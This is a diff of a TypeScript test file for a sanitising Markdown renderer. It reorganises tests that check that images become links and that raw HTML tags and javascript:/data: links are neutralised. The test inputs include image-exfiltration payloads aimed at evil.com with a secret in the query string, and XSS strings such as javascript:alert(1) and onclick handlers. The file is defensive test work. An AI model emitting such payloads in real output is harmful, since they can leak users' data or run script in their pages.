@@ -9,100 +9,74 @@ function renderMarkdown(input: string): string {
 }
 
 describe('safeMarkdownOptionsFactory', () => {
-    describe('image exfiltration prevention', () => {
-        it('should convert markdown image to a safe link', () => {
-            const result = renderMarkdown('![alt](https://evil.com/?d=SECRET)');
-            expect(result).not.toContain('<img');
-            expect(result).toContain('[image: alt]');
-            expect(result).toContain('href="https://evil.com/?d=SECRET"');
-        });
+    it.each([
+        ['inline image', '![alt](https://evil.com/?d=SECRET)'],
+        ['reference-style image', '![alt][ref]\n\n[ref]: https://evil.com/?d=SECRET'],
+        ['image nested inside a link', '[![alt](https://evil.com/?d=SECRET)](https://ok.com)'],
+    ])('renders an %s as a link labelled with its alt text, never an <img>', (_case, input) => {
+        const result = renderMarkdown(input);
 
-        it('should convert reference-style image to a safe link', () => {
-            const result = renderMarkdown('![alt][ref]\n\n[ref]: https://evil.com/?d=SECRET');
-            expect(result).not.toContain('<img');
-            expect(result).toContain('[image: alt]');
-        });
-
-        it('should escape raw <img> HTML tag', () => {
-            const result = renderMarkdown('hi <img src="https://evil.com/?d=SECRET">');
-            expect(result).not.toContain('<img');
-            expect(result).toContain('&lt;img');
-        });
-
-        it('should escape raw <video poster="..."> HTML tag', () => {
-            const result = renderMarkdown('<video poster="https://evil.com/p"></video>');
-            expect(result).not.toContain('<video');
-            expect(result).toContain('&lt;video');
-        });
-
-        it('should escape raw <picture>/<source> HTML tags', () => {
-            const result = renderMarkdown('<picture><source srcset="https://evil.com/x"></picture>');
-            expect(result).not.toContain('<picture');
-            expect(result).not.toContain('<source');
-        });
+        expect(result).not.toContain('<img');
+        expect(result).toContain('[image: alt]');
+        expect(result).toContain('href="https://evil.com/?d=SECRET"');
     });
 
-    describe('link sanitization', () => {
-        it('should strip javascript: links', () => {
-            const result = renderMarkdown('[click](javascript:alert(1))');
-            expect(result).not.toContain('href="javascript');
-            expect(result).toContain('click');
-        });
+    it('renders an image with an unsafe scheme as plain label text without a link', () => {
+        const result = renderMarkdown('![alt](javascript:alert(1))');
 
-        it('should strip data: links', () => {
-            const result = renderMarkdown('[click](data:text/html,<script>alert(1)</script>)');
-            expect(result).not.toContain('href="data:');
-        });
-
-        it('should allow https links with safe attributes', () => {
-            const result = renderMarkdown('[safe](https://example.com)');
-            expect(result).toContain('href="https://example.com"');
-            expect(result).toContain('rel="noopener noreferrer"');
-            expect(result).toContain('target="_blank"');
-        });
-
-        it('should allow mailto links', () => {
-            const result = renderMarkdown('[email](mailto:a@b.com)');
-            expect(result).toContain('href="mailto:a@b.com"');
-        });
+        expect(result).toContain('[image: alt]');
+        expect(result).not.toContain('href=');
     });
 
-    describe('safe HTML passthrough', () => {
-        it('should pass <br> through in table cells', () => {
-            const result = renderMarkdown('| a<br>b |\n|---|\n| c |');
-            expect(result).toContain('<br>');
-            expect(result).not.toContain('&lt;br');
-        });
+    it.each([
+        ['<img>', 'hi <img src="https://evil.com/?d=SECRET">', '<img'],
+        ['<video poster>', '<video poster="https://evil.com/p"></video>', '<video'],
+        ['<picture>/<source>', '<picture><source srcset="https://evil.com/x"></picture>', '<source'],
+        ['<br> with attributes', '<br onclick="alert(1)">', '<br onclick'],
+    ])('escapes raw %s HTML', (_case, input, forbiddenTag) => {
+        const result = renderMarkdown(input);
 
-        it('should pass <br/> and <br /> through', () => {
-            const result = renderMarkdown('hello<br/>world');
-            expect(result).toContain('<br>');
-            expect(result).not.toContain('&lt;br');
-        });
-
-        it('should pass <hr> through', () => {
-            const result = renderMarkdown('above\n\n<hr>\n\nbelow');
-            expect(result).toContain('<hr>');
-            expect(result).not.toContain('&lt;hr');
-        });
-
-        it('should strip HTML comments', () => {
-            const result = renderMarkdown('visible <!-- hidden --> text');
-            expect(result).not.toContain('<!--');
-            expect(result).not.toContain('hidden');
-        });
-
-        it('should still escape <br> with attributes', () => {
-            const result = renderMarkdown('<br onclick="alert(1)">');
-            expect(result).toContain('&lt;br');
-        });
+        expect(result).not.toContain(forbiddenTag);
+        expect(result).toContain('&lt;');
     });
 
-    describe('nested image inside link', () => {
-        it('should not produce <img> for image nested inside a link', () => {
-            const result = renderMarkdown('[![alt](https://evil.com)](https://ok.com)');
-            expect(result).not.toContain('<img');
-            expect(result).toContain('[image: alt]');
-        });
+    it.each([
+        ['javascript:', '[click](javascript:alert(1))'],
+        ['data:', '[click](data:text/html,<script>alert(1)</script>)'],
+    ])('drops the href of a %s link and keeps its text', (_scheme, input) => {
+        const result = renderMarkdown(input);
+
+        expect(result).not.toContain('href=');
+        expect(result).toContain('click');
+    });
+
+    it.each([
+        ['https', '[safe](https://example.com)', 'href="https://example.com"'],
+        ['mailto', '[email](mailto:a@b.com)', 'href="mailto:a@b.com"'],
+    ])('keeps a %s link and opens it in a new tab without an opener', (_scheme, input, expectedHref) => {
+        const result = renderMarkdown(input);
+
+        expect(result).toContain(expectedHref);
+        expect(result).toContain('rel="noopener noreferrer"');
+        expect(result).toContain('target="_blank"');
+    });
+
+    it.each([
+        ['<br> in a table cell', '| a<br>b |\n|---|\n| c |', '<br>'],
+        ['self-closing <br/>', 'hello<br/>world', '<br>'],
+        ['<hr>', 'above\n\n<hr>\n\nbelow', '<hr>'],
+    ])('passes %s through unescaped', (_case, input, expectedTag) => {
+        const result = renderMarkdown(input);
+
+        expect(result).toContain(expectedTag);
+        expect(result).not.toContain('&lt;');
+    });
+
+    it('strips HTML comments with their content', () => {
+        const result = renderMarkdown('visible <!-- hidden --> text');
+
+        expect(result).not.toContain('<!--');
+        expect(result).not.toContain('hidden');
+        expect(result).toContain('visible');
     });
 });
